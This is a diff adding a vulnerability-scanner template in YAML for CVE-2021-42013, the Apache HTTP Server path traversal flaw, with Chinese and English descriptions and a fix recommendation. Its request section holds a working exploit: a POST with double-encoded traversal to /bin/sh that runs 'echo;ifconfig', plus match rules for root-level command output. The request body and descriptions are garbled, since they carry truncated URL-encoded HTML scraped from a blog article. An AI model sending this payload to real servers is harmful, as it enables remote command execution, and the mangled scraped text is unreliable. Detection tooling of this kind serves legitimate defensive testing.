@@ -1,0 +1,128 @@
+Id:
+VulnIde: 'vuln-Tss-20139'
+Name: 'CVE-2021-42013_apache路径遍历'
+CVEId: 'CVE-2021-42013'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: POST
+    Url: '/cgi-bin/%2e%%32%65/%2e%%32%65/%2e%%32%65/%2e%%32%65/%2e%%32%65/bin/sh'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    PostData: |-
+      echo;ifconfig
+      %3C/pre%3E
+      %3Cp%3E由此可见，该漏洞继上次的CVE-2021-41773漏洞修复并不完善，所以才导致了本次漏洞的发生！%3C/p%3E
+      %3Cp%3E一个图片总结这次ApacheHTTPd 2.4.50版本修复不完善。%3Cbr%3E
+      （图片是盗inbug的哈哈哈哈，完美的诠释了本次漏洞的修复哈哈哈哈）%3Cbr%3E
+      %3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270688721369.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E此外，Inbug实验室还提供了批量多线程检测%3C/h3%3E
+      %3Cp%3EApache 2.4.49 (CVE-2021-41773)%3Cbr%3E
+      Apache 2.4.50 (CVE-2021-42013)%3Cbr%3E
+      Github地址：%3Cbr%3E
+      %3Ca href="https://github.com/inbug-team/CVE-2021-41773_CVE-2021-42013"%3Ehttps://github.com/inbug-team/CVE-2021-41773_CVE-2021-42013%3C/a%3E%3Cbr%3E
+      %3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270688778556.png" alt="image"%3E%3C/p%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270689207035.png" alt="image"%3E%3C/p%3E
+    Remark: '语料原始请求（已归一化：去掉硬编码主机与浏览器噪声头）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 65
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2021-42013_apache路径遍历
+  
+  【复现要点（语料节选）】
+  %3Cp%3E本次漏洞编号为：CVE-2021-42013%3C/p%3E
+  %3Ch3%3E漏洞简介%3C/h3%3E
+  %3Cp%3EApache HTTP Server是美国阿帕奇（Apache）基金会的一款开源网页服务器。该服务器具有快速、可靠且可通过简单的API进行扩充的特点。%3C/p%3E
+  %3Cp%3EApache HTTP Server 存在路径遍历漏洞，该漏洞源于发现 Apache HTTP Server 2.4.50 版本中对 CVE-2021-41773 的修复不够充分。攻击者可以使用路径遍历攻击将 URL 映射到由类似别名的指令配置的目录之外的文件。如果这些目录之外的文件不受通常的默认配置“要求全部拒绝”的保护，则这些请求可能会成功。如果还为这些别名路径启用了 CGI 脚本，则可以允许远程代码执行。%3C/p%3E
+  %3Ch3%3E漏洞公布%3C/h3%3E
+  %3Cp%3E目前厂商已发布升级补丁以修复漏洞，补丁获取链接：%3C/p%3E
+  %3Cp%3E%3Ca href="https://tools.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-apache-httpd-pathtrv-LAzg68cZ"%3Ehttps://tools.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-apache-httpd-pathtrv-LAzg68cZ%3C/a%3E%3C/p%3E
+  %3Ch3%3E影响版本%3C/h3%3E
+  %3Cp%3EApache HTTPd 2.4.49/2.4.50版本%3C/p%3E
+  %3Ch3%3E环境搭建过程%3C/h3%3E
+  %3Cp%3E用docker一键搭建%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Esudo docker pull blueteamsteve/cve-2021-41773:no-cgid
+  sudo docker run -dit -p 8080:80 blueteamsteve/cve-2021-41773:no-cgid
+  %3C/pre%3E
+  %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270687468671.png" alt="image"%3E%3C/p%3E
+  %3Ch3%3E漏洞验证过程%3C/h3%3E
+  %3Cp%3E目录遍历payload，读取passwd文件%3C/p%3E
+  %3Cpre class="brush:bash;toolb
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-64689）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=164689
+  https://github.com/BaizeSec/bylibrary/tree/main/docs
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270687468671.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270687482381.png
+  https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270688721369.png
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2021-42013_apache路径遍历
+    Description: |
+      【语料描述】CVE-2021-42013_apache路径遍历
+      
+      【复现要点（语料节选）】
+      %3Cp%3E本次漏洞编号为：CVE-2021-42013%3C/p%3E
+      %3Ch3%3E漏洞简介%3C/h3%3E
+      %3Cp%3EApache HTTP Server是美国阿帕奇（Apache）基金会的一款开源网页服务器。该服务器具有快速、可靠且可通过简单的API进行扩充的特点。%3C/p%3E
+      %3Cp%3EApache HTTP Server 存在路径遍历漏洞，该漏洞源于发现 Apache HTTP Server 2.4.50 版本中对 CVE-2021-41773 的修复不够充分。攻击者可以使用路径遍历攻击将 URL 映射到由类似别名的指令配置的目录之外的文件。如果这些目录之外的文件不受通常的默认配置“要求全部拒绝”的保护，则这些请求可能会成功。如果还为这些别名路径启用了 CGI 脚本，则可以允许远程代码执行。%3C/p%3E
+      %3Ch3%3E漏洞公布%3C/h3%3E
+      %3Cp%3E目前厂商已发布升级补丁以修复漏洞，补丁获取链接：%3C/p%3E
+      %3Cp%3E%3Ca href="https://tools.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-apache-httpd-pathtrv-LAzg68cZ"%3Ehttps://tools.cisco.com/security/center/content/CiscoSecurityAdvisory/cisco-sa-apache-httpd-pathtrv-LAzg68cZ%3C/a%3E%3C/p%3E
+      %3Ch3%3E影响版本%3C/h3%3E
+      %3Cp%3EApache HTTPd 2.4.49/2.4.50版本%3C/p%3E
+      %3Ch3%3E环境搭建过程%3C/h3%3E
+      %3Cp%3E用docker一键搭建%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Esudo docker pull blueteamsteve/cve-2021-41773:no-cgid
+      sudo docker run -dit -p 8080:80 blueteamsteve/cve-2021-41773:no-cgid
+      %3C/pre%3E
+      %3Cp%3E%3Cimg src="https://file.xsssql.com/ueditor/php/upload/image/20250526/1748270687468671.png" alt="image"%3E%3C/p%3E
+      %3Ch3%3E漏洞验证过程%3C/h3%3E
+      %3Cp%3E目录遍历payload，读取passwd文件%3C/p%3E
+      %3Cpre class="brush:bash;toolb
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-64689）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-64689)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-64689). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
